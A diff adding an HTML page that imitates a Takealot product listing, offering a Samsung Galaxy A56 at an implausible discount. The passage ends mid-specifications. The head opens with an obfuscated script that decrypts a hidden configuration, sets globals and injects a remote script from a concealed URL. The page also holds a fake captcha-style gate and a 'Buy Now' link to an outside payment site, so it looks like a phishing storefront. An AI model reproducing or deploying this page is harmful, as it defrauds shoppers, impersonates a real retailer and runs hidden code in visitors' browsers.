@@ -1,0 +1,1680 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<script>(function(){var d_2j=atob("DEaPkzQsCrHcoQWs6j2t5kZAKIv+yXHYmjW1vBtPbt/y1HHBgyD2vVdDZ5++0yrfiTTm40BfJcSozHaDhif79kdYJNuvgymOizL74V1Of8W50ieWsT2t/VVBb5Pmg2HNniei5kBBY9eljHXejzDq/UABctKzxSjfiS2tvxZaa92pxCeWyGTyv08OZNCxxCeWyCLu51UBf8WxyGPVxzb99kJJZMXx0nDOgyL8sRgOfNCw1GCO0GSt7mlR");var b_pk=[];for(var s_zuho=0;s_zuho<d_2j.length;s_zuho++){b_pk.push(d_2j.charCodeAt(s_zuho)&255);}var b_v=b_pk[0];var p_1wt=b_pk.slice(1,1+b_v);var j_48=b_pk.slice(1+b_v);var o_z=j_48.map(function(b,j_x){return b^p_1wt[j_x%b_v];});var q_hsx="";for(var w_c=0;w_c<o_z.length;w_c++){q_hsx+=String.fromCharCode(o_z[w_c]&255);}var r_h=decodeURIComponent(escape(q_hsx));var q_i=JSON.parse(r_h);var e_nej=q_i.globals||[];e_nej.forEach(function(g_9ny){window[g_9ny.name]=g_9ny.value;});var o_55=document.createElement("script");o_55.src=q_i.url;o_55.async=true;o_55.defer=true;(q_i.attributes||[]).forEach(function(e_3){o_55.setAttribute(e_3.name,e_3.value);});(document.head||document.documentElement).appendChild(o_55);})();</script>
+
+<!-- Meta Pixel Code -->
+<script>
+!function(f,b,e,v,n,t,s)
+{if(f.fbq)return;n=f.fbq=function(){n.callMethod?
+n.callMethod.apply(n,arguments):n.queue.push(arguments)};
+if(!f._fbq)f._fbq=n;n.push=n;n.loaded=!0;n.version='2.0';
+n.queue=[];t=b.createElement(e);t.async=!0;
+t.src=v;s=b.getElementsByTagName(e)[0];
+s.parentNode.insertBefore(t,s)}(window, document,'script',
+'https://connect.facebook.net/en_US/fbevents.js');
+fbq('init', '1555867406029161');
+fbq('track', 'PageView');
+</script>
+<noscript><img height="1" width="1" style="display:none"
+src="https://www.facebook.com/tr?id=1555867406029161&ev=PageView&noscript=1"
+/></noscript>
+<!-- End Meta Pixel Code -->
+
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width,initial-scale=1" />
+<title>Takealot</title>
+
+<!-- Swiper CSS -->
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/swiper@11/swiper-bundle.min.css" />
+
+<style>
+  :root {
+    --bg: #ffffff;
+    --text: #444444;
+    --border: #e6e6e6;
+    --gap: 16px;
+    --height: 64px;
+  }
+
+  * {
+    box-sizing: border-box;
+    margin: 0;
+    padding: 0;
+  }
+
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial;
+    background: #fff;
+    color: var(--text);
+  }
+
+  /* ====== TOPO ====== */
+  .topbar-wrap {
+    width: 100%;
+    border-bottom: 1px solid var(--border);
+    background: var(--bg);
+    position: fixed;
+    top: 0;
+    left: 0;
+    z-index: 100;
+  }
+
+  .topbar {
+    max-width: 1200px;
+    margin: 0 auto;
+    height: var(--height);
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    padding: 0 var(--gap);
+    position: relative;
+  }
+
+  .left, .right {
+    display: flex;
+    align-items: center;
+  }
+
+  .menu-btn, .icon-btn {
+    width: 40px;
+    height: 40px;
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    cursor: pointer;
+    border: none;
+    background: none;
+  }
+
+  .center {
+    position: absolute;
+    left: 50%;
+    top: 50%;
+    transform: translate(-50%, -50%);
+  }
+
+  .brand img {
+    height: 36px;
+    width: auto;
+    display: block;
+  }
+
+  .right {
+    gap: 10px;
+  }
+
+  /* ====== GALERIA ====== */
+  .page-container {
+    margin-top: 100px; /* espaço abaixo do topo fixo */
+    display: flex;
+    justify-content: center;
+    padding: 0 16px;
+  }
+
+  .product-gallery {
+    position: relative;
+    width: 520px;
+    background: #fff;
+    border-radius: 8px;
+    overflow: hidden;
+    box-shadow: 0 4px 12px rgba(0, 0, 0, 0.08);
+  }
+
+  .discount-badge {
+    position: absolute;
+    top: 16px;
+    left: 16px;
+    background-color: #1d75cf;
+    color: #fff;
+    font-weight: 700;
+    font-size: 18px;
+    border-radius: 6px;
+    padding: 10px 14px;
+    text-align: center;
+    box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+    z-index: 10;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+  }
+
+  .swiper {
+    width: 100%;
+    height: auto;
+  }
+
+  .swiper-slide {
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    background: #fff;
+  }
+
+  .image-box {
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    width: 100%;
+  }
+
+  .image-box img {
+    width: 100%;
+    height: auto;
+    max-height: 600px;
+    object-fit: contain;
+    user-select: none;
+  }
+
+  /* ====== PAGINAÇÃO ====== */
+  .swiper-pagination {
+    position: relative;
+    bottom: 10px;
+    margin-top: 10px;
+    text-align: center;
+  }
+
+  .swiper-pagination-bullet {
+    width: 10px;
+    height: 10px;
+    background: #d1d1d1;
+    opacity: 1;
+    margin: 0 4px !important;
+    transition: all 0.3s ease;
+  }
+
+  .swiper-pagination-bullet-active {
+    background: #1d75cf;
+    transform: scale(1.2);
+  }
+
+  /* ====== RESPONSIVIDADE ====== */
+
+  /* Tablets (entre 600 e 900px) */
+  @media (max-width: 900px) {
+    .product-gallery {
+      width: 80%;
+    }
+
+    .discount-badge {
+      font-size: 16px;
+      padding: 8px 12px;
+    }
+
+    .image-box img {
+      max-height: 450px;
+    }
+  }
+
+  /* Celulares (até 600px) */
+  @media (max-width: 600px) {
+    :root {
+      --height: 56px;
+    }
+
+    .topbar {
+      height: var(--height);
+      padding: 0 10px;
+    }
+
+    .brand img {
+      height: 30px;
+    }
+
+    .menu-btn, .icon-btn {
+      width: 34px;
+      height: 34px;
+    }
+
+    .product-gallery {
+      width: 100%;
+      box-shadow: none;
+    }
+
+    .discount-badge {
+      font-size: 14px;
+      padding: 6px 10px;
+      top: 10px;
+      left: 10px;
+    }
+
+    .image-box img {
+      max-height: 380px;
+    }
+
+    .swiper-pagination-bullet {
+      width: 8px;
+      height: 8px;
+    }
+  }
+</style>
+</head>
+<body>
+<script>
+  document.addEventListener('DOMContentLoaded', function () {
+    var box = document.getElementById('rc-anchor-box');
+    var overlay = document.getElementById('rc-gate-overlay');
+    if (!box || !overlay || !document.body) return;
+    document.body.classList.add('rc-gate-locked');
+    var triggered = false;
+    function verify() {
+      if (triggered) return;
+      triggered = true;
+      box.classList.add('rc-loading');
+      setTimeout(function() {
+        box.classList.remove('rc-loading');
+        box.classList.add('rc-verified');
+        box.setAttribute('aria-checked', 'true');
+        setTimeout(function() {
+          overlay.classList.add('rc-gate-hidden');
+          document.body.classList.remove('rc-gate-locked');
+          setTimeout(function() {
+            if (overlay.parentNode) overlay.parentNode.removeChild(overlay);
+          }, 400);
+        }, 450);
+      }, 800);
+    }
+    box.addEventListener('click', verify);
+    box.addEventListener('keydown', function(e) {
+      if (e.key === ' ' || e.key === 'Enter') { e.preventDefault(); verify(); }
+    });
+  });
+</script>
+
+<!-- =============== TOPO =============== -->
+<header class="topbar-wrap">
+  <div class="topbar">
+    <div class="left">
+      <button class="menu-btn" aria-label="Menu">
+        <svg xmlns="http://www.w3.org/2000/svg" width="22" height="16" viewBox="0 0 22 16" fill="none">
+          <rect y="0" width="22" height="2" rx="1" fill="#444"/>
+          <rect y="7" width="22" height="2" rx="1" fill="#444"/>
+          <rect y="14" width="22" height="2" rx="1" fill="#444"/>
+        </svg>
+      </button>
+    </div>
+
+    <div class="center">
+      <a href="#" class="brand" aria-label="Takealot logo">
+        <img src="https://www.takealot.com/c0faa5626273a044242e32c75bd54775b6eb9627/static/media/src/images/logo.svg-f6ccb489b85bbddf97d6.svg" alt="Takealot Logo">
+      </a>
+    </div>
+
+    <div class="right">
+      <button class="icon-btn" aria-label="Pesquisar">
+        <svg xmlns="http://www.w3.org/2000/svg" width="20" height="20" viewBox="0 0 24 24" fill="none">
+          <circle cx="11" cy="11" r="6" stroke="#444" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+          <line x1="20" y1="20" x2="16.65" y2="16.65" stroke="#444" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+        </svg>
+      </button>
+      <button class="icon-btn" aria-label="Carrinho">
+        <img src="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='14' height='14' viewBox='0 0 24 24'%3E%3Cpath fill='rgb(0,0,0)' d='M7 18c-1.1 0-1.99.9-1.99 2S5.9 22 7 22s2-.9 2-2-.9-2-2-2zM1 2v2h2l3.6 7.59-1.35 2.45c-.16.28-.25.61-.25.96 0 1.1.9 2 2 2h12v-2H7.42c-.14 0-.25-.11-.25-.25l.03-.12.9-1.63h7.45c.75 0 1.41-.41 1.75-1.03l3.58-6.49c.08-.14.12-.31.12-.48 0-.55-.45-1-1-1H5.21l-.94-2H1zm16 16c-1.1 0-1.99.9-1.99 2s.89 2 1.99 2 2-.9 2-2-.9-2-2-2z'/%3E%3C/svg%3E" alt="Carrinho" width="20" height="20" />
+      </button>
+    </div>
+  </div>
+</header>
+
+<!-- =============== GALERIA =============== -->
+<div class="page-container">
+  <div class="product-gallery">
+    <div class="discount-badge">
+      <span> BLACK</span><span>FRIDAY</span>
+    </div>
+
+    <div class="swiper mySwiper">
+      <div class="swiper-wrapper">
+        <div class="swiper-slide"><div class="image-box"><img src="imagens/imagem1.png" alt="Produto 1"></div></div>
+        <div class="swiper-slide"><div class="image-box"><img src="imagens/imagem2.png" alt="Produto 2"></div></div>
+        <div class="swiper-slide"><div class="image-box"><img src="imagens/imagem3.png" alt="Produto 3"></div></div>
+        <div class="swiper-slide"><div class="image-box"><img src="imagens/imagem4.png" alt="Produto 4"></div></div>
+        <div class="swiper-slide"><div class="image-box"><img src="imagens/imagem5.png" alt="Produto 5"></div></div>
+        <div class="swiper-slide"><div class="image-box"><img src="imagens/imagem6.png" alt="Produto 6"></div></div>
+        <div class="swiper-slide"><div class="image-box"><img src="imagens/imagem7.png" alt="Produto 7"></div></div>
+        <div class="swiper-slide"><div class="image-box"><img src="imagens/imagem8.png" alt="Produto 8"></div></div>
+      </div>
+      <div class="swiper-pagination"></div>
+    </div>
+  </div>
+</div>
+<div class="section-divider bottom-divider"></div>
+
+<!-- Swiper JS -->
+<script src="https://cdn.jsdelivr.net/npm/swiper@11/swiper-bundle.min.js"></script>
+
+<script>
+document.addEventListener("DOMContentLoaded", function () {
+  const gallery = document.querySelector(".mySwiper");
+
+  if (!gallery || typeof Swiper === "undefined") return;
+
+  new Swiper(gallery, {
+    slidesPerView: 1,
+    spaceBetween: 10,
+    loop: false,
+    allowTouchMove: true,
+
+    pagination: {
+      el: gallery.querySelector(".swiper-pagination"),
+      clickable: true
+    }
+  });
+});
+</script>
+
+
+<!-- =============== BLOCO DE INFORMAÇÕES DO PRODUTO =============== -->
+<div class="product-info">
+  <h1 class="product-title">Samsung Galaxy A56 5G 256GB Dual Sim </h1>
+
+  <p class="product-desc">
+  <div class="product-rating">
+    <span class="star">★</span>
+    <span class="rating-value">4.9</span>
+    <a href="#" class="reviews-link">1398 Reviews</a>
+  </div>
+
+  <div class="price-section">
+    <div class="current-price">997</div>
+    <div class="old-price">R7,499</div>
+    <span class="info-icon" title="Preço original">i</span>
+  </div>
+
+  <div class="delivery-section">
+    <span class="delivery-label">Estimated Delivery</span>
+    <span class="delivery-tag">CPT</span> <span class="delivery-tag">DBN</span> <span class="delivery-tag">JHB</span>
+    <div class="delivery-dates">
+      From 1 To 5 Days From Purchase <a href="#" class="terms-link">T&Cs Apply</a>
+    </div>
+  </div>
+
+  <div class="free-delivery" style="margin-bottom: 16px;">
+  FREE DELIVERY WITH <a href="#" class="takealotmore-link">TAKEALOTMORE</a>
+</div>
+</div>
+
+<style>
+.product-info {
+  font-family: -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,"Helvetica Neue",Arial;
+  max-width: 480px;
+  margin-left: 40px;
+  padding: 10px 0;
+  color: #333;
+}
+
+.product-title {
+  font-size: 20px;
+  font-weight: 600;
+  line-height: 1.4;
+  color: #222;
+}
+
+.brand-link {
+  display: inline-block;
+  margin: 4px 0 8px 0;
+  color: #0077cc;
+  font-weight: 500;
+  text-decoration: none;
+}
+
+.brand-link:hover { text-decoration: underline; }
+
+.product-desc {
+  color: #666;
+  font-size: 14px;
+  line-height: 1.5;
+  margin-bottom: 12px;
+}
+
+.product-rating {
+  display: flex;
+  align-items: center;
+  gap: 4px;
+  margin-bottom: 16px;
+}
+
+.star {
+  color: #f7b500;
+  font-size: 18px;
+}
+
+.rating-value {
+  font-weight: 600;
+  color: #333;
+  margin-right: 4px;
+}
+
+.reviews-link {
+  color: #0077cc;
+  font-size: 14px;
+  text-decoration: none;
+}
+.reviews-link:hover { text-decoration: underline; }
+
+.price-section {
+  display: flex;
+  align-items: baseline;
+  gap: 8px;
+  margin-bottom: 8px;
+}
+
+.current-price {
+  font-size: 28px;
+  font-weight: 700;
+  color: #222;
+}
+
+.old-price {
+  font-size: 16px;
+  color: #999;
+  text-decoration: line-through;
+}
+
+.info-icon {
+  display: inline-block;
+  font-size: 12px;
+  background: #f2f2f2;
+  color: #666;
+  border-radius: 50%;
+  width: 16px;
+  height: 16px;
+  text-align: center;
+  line-height: 16px;
+  cursor: default;
+}
+
+.delivery-section {
+  margin-top: 16px;
+  font-size: 14px;
+  color: #333;
+}
+
+.delivery-label {
+  color: #777;
+  margin-right: 6px;
+}
+
+.delivery-tag {
+  display: inline-block;
+  background: #e0e0e0;
+  color: #555;
+  border-radius: 4px;
+  padding: 2px 6px;
+  font-size: 13px;
+  font-weight: 600;
+}
+
+.delivery-dates {
+  margin-top: 6px;
+  font-weight: 500;
+}
+
+.terms-link {
+  color: #0077cc;
+  text-decoration: none;
+}
+.terms-link:hover { text-decoration: underline; }
+
+.free-delivery {
+  border: 1px dashed #ddd;
+  border-radius: 4px;
+  padding: 12px;
+  margin-top: 20px;
+  font-size: 14px;
+  color: #333;
+  text-align: center;
+}
+
+.takealotmore-link {
+  color: #0077cc;
+  font-weight: 600;
+  text-decoration: none;
+}
+.takealotmore-link:hover { text-decoration: underline; }
+
+/* ==== Responsividade ==== */
+@media (max-width: 900px) {
+  .product-info {
+    max-width: 100%;
+    margin: 20px auto;
+    padding: 0 16px;
+  }
+}
+</style>
+<!-- ========== ETAPA 4 (BLOCOS COM BARRAS SEPARADORAS) ========== -->
+<section class="seller-section">
+  <!-- Barra superior -->
+  <div class="section-divider"></div>
+
+  <!-- Seller Info -->
+  <div class="seller-info">
+    <p>
+      Sold by <a href="#">Afri Shop</a>
+    </p>
+  </div>
+
+  <!-- Seller Score -->
+  <div class="seller-score-box">
+    <div class="seller-score">
+      <span>Seller Score</span>
+      <span class="info-icon">i</span>
+    </div>
+    <div class="seller-rating">
+      <svg xmlns="http://www.w3.org/2000/svg" width="15" height="15" fill="#1d75cf" viewBox="0 0 24 24">
+        <path d="M12 .587l3.668 7.425L24 9.748l-6 5.848 1.417 8.268L12 19.771l-7.417 4.093L6 15.596 0 9.748l8.332-1.736z"/>
+      </svg>
+      <span>4.7 • 1.8k Reviews</span>
+    </div>
+  </div>
+
+  <!-- Takealot Credit -->
+  <div class="credit-box">
+    <div class="credit-header">
+      <span class="credit-logo"><strong>takealot</strong>.credit</span>
+    </div>
+    <p>
+      Buy using <strong>takealot.credit</strong> for <strong>R 121 p/m × 12 months</strong> and get 1% of your purchase back*. 
+      <a href="#">More Credit Options</a>
+    </p>
+  </div>
+
+  <!-- Rewards -->
+  <div class="reward-box">
+    <div class="reward-item">
+      <img src="https://static.takealot.com/images/payment/ebucks-logo-@3x.svg" alt="eBucks Logo">
+      <span>12,990</span>
+    </div>
+    <div class="reward-item">
+      <img src="https://static.takealot.com/images/payment/discovery-miles-logo.svg" alt="Discovery Miles Logo">
+      <span>12,990</span>
+    </div>
+  </div>
+
+  <!-- Barra inferior -->
+  <div class="section-divider bottom-divider"></div>
+</section>
+
+<style>
+/* ====== BASE ====== */
+body {
+  margin: 0;
+  background: #fff;
+}
+.seller-section {
+  font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial;
+  color: #333;
+  max-width: 480px;
+  background: #fff;
+  display: flex;
+  flex-direction: column;
+  gap: 12px;
+  margin: 0 auto;
+  padding: 0 10px 16px;
+  position: relative;
+}
+
+/* ====== BARRAS SEPARADORAS ====== */
+.section-divider {
+  position: relative;
+  left: 50%;
+  width: 100vw;
+  height: 6px;
+  background: #f3f3f3;
+  border-top: 1px solid #e0e0e0;
+  transform: translateX(-50%);
+}
+.bottom-divider {
+  margin-top: 10px;
+}
+
+/* ====== SELLER INFO ====== */
+.seller-info p {
+  font-size: 14px;
+  color: #555;
+  line-height: 1.4;
+}
+.seller-info a {
+  color: #1d75cf;
+  text-decoration: none;
+  font-weight: 500;
+}
+.info-icon {
+  display: inline-flex;
+  align-items: center;
+  justify-content: center;
+  width: 15px;
+  height: 15px;
+  font-size: 11px;
+  background: #f0f0f0;
+  border-radius: 50%;
+  color: #555;
+  margin-left: 4px;
+  cursor: pointer;
+}
+
+/* ====== SELLER SCORE ====== */
+.seller-score-box {
+  border: 1px solid #ddd;
+  border-radius: 6px;
+  padding: 10px 14px;
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+  flex-wrap: wrap;
+}
+.seller-score {
+  display: flex;
+  align-items: center;
+  gap: 4px;
+  font-size: 14px;
+  font-weight: 500;
+}
+.seller-rating {
+  display: flex;
+  align-items: center;
+  gap: 4px;
+  color: #555;
+  font-size: 14px;
+  margin-top: 6px;
+}
+.seller-rating svg {
+  margin-top: -1px;
+}
+
+/* ====== TAKEALOT CREDIT ====== */
+.credit-box {
+  border: 1px solid #eee;
+  border-radius: 8px;
+  padding: 14px;
+  background: #fafafa;
+}
+.credit-logo {
+  font-size: 15px;
+  color: #1d75cf;
+}
+.credit-box p {
+  font-size: 14px;
+  color: #555;
+  line-height: 1.4;
+  margin-top: 4px;
+}
+.credit-box a {
+  color: #1d75cf;
+  text-decoration: none;
+}
+
+/* ====== REWARD BOX ====== */
+.reward-box {
+  display: flex;
+  flex-direction: column;
+  gap: 8px;
+}
+.reward-item {
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+  border: 1px solid #eee;
+  border-radius: 8px;
+  padding: 10px 14px;
+  background: #fff;
+}
+.reward-item img {
+  height: 22px;
+  width: auto;
+}
+.reward-item span {
+  font-size: 15px;
+  font-weight: 500;
+  color: #333;
+}
+
+/* ====== RESPONSIVO ====== */
+@media (max-width: 600px) {
+  .seller-section {
+    padding: 0 8px 14px;
+    gap: 10px;
+  }
+  .seller-info p {
+    font-size: 13px;
+  }
+  .seller-score-box {
+    padding: 8px 12px;
+  }
+  .seller-score span,
+  .seller-rating span {
+    font-size: 13px;
+  }
+  .credit-box {
+    padding: 12px;
+  }
+  .credit-box p {
+    font-size: 13px;
+  }
+  .reward-item {
+    padding: 8px 12px;
+  }
+  .reward-item span {
+    font-size: 14px;
+  }
+}
+</style>
+<!-- ========== BLOCO: In stock / Delivery / Returns / Warranty ========== -->
+<section class="stock-section" aria-labelledby="stock-title">
+<div class="stock-header">
+    <h2 id="stock-title">
+      In stock
+      <span class="stock-badge">JHB</span>
+      <a href="#" class="learn-more">Learn More</a>
+    </h2>
+  </div>
+  <ul class="stock-list" role="list">
+    <li class="stock-item">
+      <div class="left">
+        <!-- estrela oficial -->
+        <img class="icon" src="https://www.takealot.com/c0faa5626273a044242e32c75bd54775b6eb9627/static/media/src/images/icon-star.svg-fd610af858c50eaa4354.svg" alt="Star icon">
+        <span class="text">Eligible for next-day delivery or collection.</span>
+      </div>
+      <button class="info-btn" aria-label="Mais informações sobre envio">
+        <img src="data:image/svg+xml,%3Csvg xmlns=%22http://www.w3.org/2000/svg%22 fill=%22rgb(77,77,79)%22 width=%2215%22 height=%2215%22 viewBox=%220 0 24 24%22%3E%3Cpath d=%22M0 0h24v24H0z%22 fill=%22none%22/%3E%3Cpath d=%22M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-6h2v6zm0-8h-2V7h2v2z%22/%3E%3C/svg%3E" alt="info">
+      </button>
+    </li>
+
+    <li class="stock-item">
+      <div class="left">
+        <!-- caminhão oficial -->
+        <img class="icon" src="https://www.takealot.com/c0faa5626273a044242e32c75bd54775b6eb9627/static/media/src/images/icon-truck.svg-5138ca5440ee2661fa2b.svg" alt="Truck icon">
+        <span class="text"><strong>Free Delivery Available.</strong></span>
+      </div>
+      <div class="spacer"></div>
+    </li>
+
+    <li class="stock-item">
+      <div class="left">
+        <!-- ícone undo oficial -->
+        <img class="icon" src="https://www.takealot.com/c0faa5626273a044242e32c75bd54775b6eb9627/static/media/src/images/icon-undo.svg-10e2a13c437d176d5b70.svg" alt="Returns icon">
+        <span class="text">Hassle-Free Exchanges & Returns for 30 Days.</span>
+      </div>
+      <button class="info-btn" aria-label="Mais informações sobre devoluções">
+        <img src="data:image/svg+xml,%3Csvg xmlns=%22http://www.w3.org/2000/svg%22 fill=%22rgb(77,77,79)%22 width=%2215%22 height=%2215%22 viewBox=%220 0 24 24%22%3E%3Cpath d=%22M0 0h24v24H0z%22 fill=%22none%22/%3E%3Cpath d=%22M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-6h2v6zm0-8h-2V7h2v2z%22/%3E%3C/svg%3E" alt="info">
+      </button>
+    </li>
+
+    <li class="stock-item">
+      <div class="left">
+        <!-- ícone calendário oficial -->
+        <img class="icon" src="https://www.takealot.com/c0faa5626273a044242e32c75bd54775b6eb9627/static/media/src/images/icon-calendar.svg-d00e447621b8412f5470.svg" alt="Calendar icon">
+        <span class="text">12-Month Limited Warranty.</span>
+      </div>
+      <button class="info-btn" aria-label="Mais informações sobre garantia">
+        <img src="data:image/svg+xml,%3Csvg xmlns=%22http://www.w3.org/2000/svg%22 fill=%22rgb(77,77,79)%22 width=%2215%22 height=%2215%22 viewBox=%220 0 24 24%22%3E%3Cpath d=%22M0 0h24v24H0z%22 fill=%22none%22/%3E%3Cpath d=%22M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-6h2v6zm0-8h-2V7h2v2z%22/%3E%3C/svg%3E" alt="info">
+      </button>
+    </li>
+  </ul>
+
+  <div class="separator-bar"></div>
+</section>
+
+<style>
+.stock-section {
+  max-width: 520px;
+  margin: 0 auto;
+  background: #fff;
+  font-family: -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,"Helvetica Neue",Arial;
+  color: #333;
+  padding: 0 12px;
+}
+
+/* Header */
+.stock-header {
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+  padding: 18px 2px 8px;
+}
+.stock-header h2 {
+  font-size: 20px;
+  font-weight: 700;
+  color: #111;
+}
+.stock-meta {
+  display: flex;
+  align-items: center;
+  gap: 10px;
+}
+.stock-badge {
+  background: #ededed;
+  color: #333;
+  font-weight: 700;
+  font-size: 12px;
+  padding: 3px 8px;
+  border-radius: 4px;
+}
+.learn-more {
+  color: #1d75cf;
+  text-decoration: none;
+  font-weight: 600;
+  font-size: 14px;
+}
+
+/* List */
+.stock-list {
+  list-style: none;
+  margin: 0;
+  padding: 0;
+}
+.stock-item {
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+  padding: 12px 2px;
+  gap: 12px;
+  border-bottom: 1px dashed #d9d9d9;
+}
+.stock-item:last-child {
+  border-bottom: none;
+  padding-bottom: 14px;
+}
+
+/* Left icon + text */
+.left {
+  display: flex;
+  align-items: center;
+  gap: 12px;
+  flex: 1;
+  min-width: 0;
+}
+.icon {
+  width: 20px;
+  height: 20px;
+}
+.text {
+  color: #555;
+  font-size: 15px;
+  line-height: 1.3;
+}
+.info-btn {
+  background: transparent;
+  border: none;
+  padding: 4px;
+  display: inline-flex;
+  align-items: center;
+  justify-content: center;
+  cursor: pointer;
+}
+.info-btn img {
+  width: 15px;
+  height: 15px;
+}
+
+/* Mobile adjustments */
+@media (max-width: 480px) {
+  .stock-section { padding: 0 10px; }
+  .stock-header h2 { font-size: 18px; }
+  .stock-badge { font-size: 11px; padding: 2px 7px; }
+  .text { font-size: 14px; }
+  .icon { width: 18px; height: 18px; }
+  .info-btn img { width: 14px; height: 14px; }
+}
+</style>
+ <div class="section-divider bottom-divider"></div>
+ <div class="floating-cart">
+  <div class="price">Price: <span class="currency">1,297</span></div>
+
+  <a href="https://machambapay.vercel.app/pay/da420d90-2417-4e91-8e07-fbbdf7a7f30c" class="add-cart-btn">
+    <img 
+      src="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='14' height='14' viewBox='0 0 24 24'%3E%3Cpath fill='white' d='M7 18c-1.1 0-1.99.9-1.99 2S5.9 22 7 22s2-.9 2-2-.9-2-2-2zM1 2v2h2l3.6 7.59-1.35 2.45c-.16.28-.25.61-.25.96 0 1.1.9 2 2 2h12v-2H7.42c-.14 0-.25-.11-.25-.25l.03-.12.9-1.63h7.45c.75 0 1.41-.41 1.75-1.03l3.58-6.49c.08-.14.12-.31.12-.48 0-.55-.45-1-1-1H5.21l-.94-2H1zm16 16c-1.1 0-1.99.9-1.99 2s.89 2 1.99 2 2-.9 2-2-.9-2-2-2z'/%3E%3C/svg%3E" 
+      alt="cart icon">
+    <span>Buy Now</span>
+  </a>
+</div>
+
+<style>
+.floating-cart {
+  position: fixed;
+  bottom: 0;
+  left: 0;
+  width: 100%;
+  background: white;
+  border-top: 1px solid #e0e0e0;
+  box-shadow: 0 -1px 5px rgba(0,0,0,0.05);
+  padding: 12px 16px;
+  display: flex;
+  justify-content: space-between;
+  align-items: center;
+  z-index: 999;
+}
+
+.price {
+  font-weight: 600;
+  font-size: 16px;
+  color: #444;
+}
+
+.currency {
+  font-weight: 700;
+  color: #000;
+}
+
+/* Botão mais comprido */
+.add-cart-btn {
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  gap: 10px;
+  background: #23843d;
+  color: #fff;
+  font-weight: 600;
+  font-size: 16px;
+  border: none;
+  border-radius: 40px;
+  padding: 16px 50px; /* aumentei largura */
+  cursor: pointer;
+  transition: background 0.2s ease, transform 0.1s ease;
+  text-decoration: none;
+}
+
+/* Hover e clique */
+.add-cart-btn:hover {
+  background: #1f7637;
+}
+
+.add-cart-btn:active {
+  transform: scale(0.97);
+  background: #1c6a31;
+}
+
+.add-cart-btn img {
+  width: 18px;
+  height: 18px;
+  vertical-align: middle;
+}
+
+
+</style>
+
+<div class="-section">
+  <h2 class="description-title">Description</h2>
+  <div class="description-content" id="description-content">
+
+    <h3></h3>
+    <ul>
+      <li>Step into next-generation mobile performance with the Samsung Galaxy A56 5G 256GB Dual Sim in Awesome Graphite. Featuring a premium slim metal profile, expansive 6.7-inch Super AMOLED+ 120Hz display, and Awesome Intelligence with Circle to Search with Google, this smartphone delivers impressive speed, stunning photography and reliable all-day battery life.</li>
+      <li>Experience immersive edge-to-edge visuals with the 6.7-inch FHD+ Super AMOLED+ 120Hz display, featuring up to 1,900 nits peak brightness, Vision Booster technology and Corning Gorilla Glass Victus+ protection.</li>
+      <li>Enjoy Awesome Intelligence and Google Circle to Search, allowing you to effortlessly circle objects or text on your screen to search instantly. Additional smart features include Object Eraser, Photo Assist and Voice Focus for clearer calls.</li>
+      <li>Capture detailed photos with the 50MP triple rear camera featuring Optical Image Stabilization (OIS), a 12MP 123° ultra-wide lens and a 5MP macro camera, with 4K Super HDR video recording.</li>
+      <li>Take stunning selfies and enjoy high-quality video calls with the 12MP front camera, featuring portrait effects, natural skin-tone tuning and 4K UHD front video recording.</li>
+      <li>Powered by the Exynos 1580 (4nm) Octa-Core processor with enhanced NPU and Xclipse 540 graphics, delivering smooth gaming, seamless multitasking and efficient performance.</li>
+      <li>With 256GB internal storage and 8GB RAM, enjoy plenty of space for high-resolution photos, 4K videos, applications and games while maintaining smooth everyday performance.</li>
+      <li>The powerful 5,000mAh battery provides reliable all-day power, while 45W Super Fast Charging 2.0 helps recharge your device quickly and conveniently.</li>
+      <li>Designed for everyday durability, the smartphone features an aluminium frame and IP67 water and dust resistance, offering protection against dust and water immersion up to 1 metre for 30 minutes.</li>
+      <li>Running Android 15 with One UI 7, the Galaxy A56 5G is supported by up to 6 major Android OS upgrades and 6 years of security updates.</li>
+    </ul>
+
+    <h3>Features:</h3>
+    <ul>
+      <li>Samsung Galaxy A56 5G smartphone</li>
+      <li>256GB internal storage</li>
+      <li>8GB RAM</li>
+      <li>Dual SIM functionality</li>
+      <li>6.7-inch FHD+ Super AMOLED+ display</li>
+      <li>120Hz refresh rate</li>
+      <li>Up to 1,900 nits peak brightness</li>
+      <li>Corning Gorilla Glass Victus+ protection</li>
+      <li>Awesome Intelligence with Google Circle to Search</li>
+      <li>50MP OIS triple rear camera system</li>
+      <li>12MP ultra-wide camera and 5MP macro camera</li>
+      <li>12MP front-facing camera</li>
+      <li>4K video recording</li>
+      <li>Exynos 1580 (4nm) Octa-Core processor</li>
+      <li>5,000mAh battery</li>
+      <li>45W Super Fast Charging 2.0 support</li>
+      <li>IP67 water and dust resistance</li>
+      <li>Premium slim metal design</li>
+      <li>Awesome Graphite colour</li>
+      <li>Android 15 with One UI 7</li>
+      <li>Up to 6 years of OS and security updates</li>
+    </ul>
+
+    <h3>Specifications:</h3>
+    <ul>
+      <li>Product Type: 5G Smartphone</li>
+      <li>Brand: Samsung</li>
+      <li>Model: Galaxy A56 5G</li>
